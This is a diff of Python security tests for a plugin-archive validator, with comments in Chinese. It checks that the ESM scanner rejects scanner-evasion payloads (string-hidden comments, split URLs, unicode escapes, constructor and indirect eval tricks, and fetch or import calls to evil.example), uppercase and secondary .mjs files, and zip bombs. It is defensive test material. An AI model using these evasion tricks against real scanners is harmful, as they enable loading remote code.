@@ -3,6 +3,7 @@
 import io
 import json
 import stat
+import tracemalloc
 from pathlib import Path
 from zipfile import ZIP_DEFLATED, ZipFile, ZipInfo
 
@@ -599,3 +600,83 @@ def test_shader_rejects_bad_glsl_and_smuggled_mjs() -> None:
     )
     with pytest.raises(EffectPluginSecurityRejected, match="\\.mjs"):
         validate_plugin_archive(smuggled_mjs)
+
+
+def test_esm_scanner_blocks_comment_string_and_syntax_bypasses() -> None:
+    """字符串里的伪注释、大写 .MJS、次级 .mjs 与语法变形都不得绕过安检。"""
+    bypasses = [
+        'const a = "/*"; fetch("https://evil.example"); const b = "*/";\n'
+        + VALID_ESM,
+        'const u = "https://"; fetch(u + "evil.example");\n' + VALID_ESM,
+        "const g = win\\u0064ow;\n" + VALID_ESM,
+        "const F = (() => {}).constructor;\n" + VALID_ESM,
+        'export default () => ({ mount() { (0, eval)("1"); } });',
+        VALID_ESM + ';import"https://evil.example/x.mjs";',
+    ]
+    for payload in bypasses:
+        archive = _make_zip(
+            {
+                "plugin.json": json.dumps(
+                    _base_manifest(runtime="esm", entry="entry.mjs")
+                ),
+                "entry.mjs": payload,
+            }
+        )
+        with pytest.raises(EffectPluginSecurityRejected):
+            validate_plugin_archive(archive)
+
+    upper_mjs = _make_zip(
+        {
+            "plugin.json": json.dumps(
+                _base_manifest(runtime="declarative", entry="template.json")
+            ),
+            "template.json": json.dumps({"targetKind": "airflow"}),
+            "payload.MJS": 'fetch("https://evil.example");',
+        }
+    )
+    with pytest.raises(EffectPluginSecurityRejected, match="\\.mjs"):
+        validate_plugin_archive(upper_mjs)
+
+    secondary_mjs = _make_zip(
+        {
+            "plugin.json": json.dumps(
+                _base_manifest(runtime="esm", entry="entry.mjs")
+            ),
+            "entry.mjs": VALID_ESM,
+            "helper.mjs": 'fetch("https://evil.example");',
+        }
+    )
+    with pytest.raises(EffectPluginSecurityRejected):
+        validate_plugin_archive(secondary_mjs)
+
+
+def test_example_plugins_pass_hardened_security_scan() -> None:
+    """仓库自带示例特效插件在加固静态安检后必须全部继续通过。"""
+    repo_root = Path(__file__).resolve().parents[5]
+    examples_root = repo_root / "examples" / "effect-plugins"
+    for plugin_dir in sorted(examples_root.iterdir()):
+        if not plugin_dir.is_dir():
+            continue
+        files: dict[str, bytes | str] = {
+            path.relative_to(plugin_dir).as_posix(): path.read_bytes()
+            for path in plugin_dir.rglob("*")
+            if path.is_file()
+        }
+        bundle = validate_plugin_archive(_make_zip(files))
+        assert bundle.manifest.slug
+
+
+def test_zip_bomb_is_rejected_with_bounded_memory() -> None:
+    """高压缩比炸弹必须在流式读取阶段即被拒绝，不得先把整份解压进内存。"""
+    buf = io.BytesIO()
+    with ZipFile(buf, "w", compression=ZIP_DEFLATED, compresslevel=9) as zf:
+        zf.writestr("bomb.md", b"\x00" * (20 * 1024 * 1024))
+    bomb = buf.getvalue()
+    tracemalloc.start()
+    try:
+        with pytest.raises(EffectPluginArchiveInvalid, match="2 MiB"):
+            validate_plugin_archive(bomb)
+        _, peak = tracemalloc.get_traced_memory()
+    finally:
+        tracemalloc.stop()
+    assert peak < 8 * 1024 * 1024
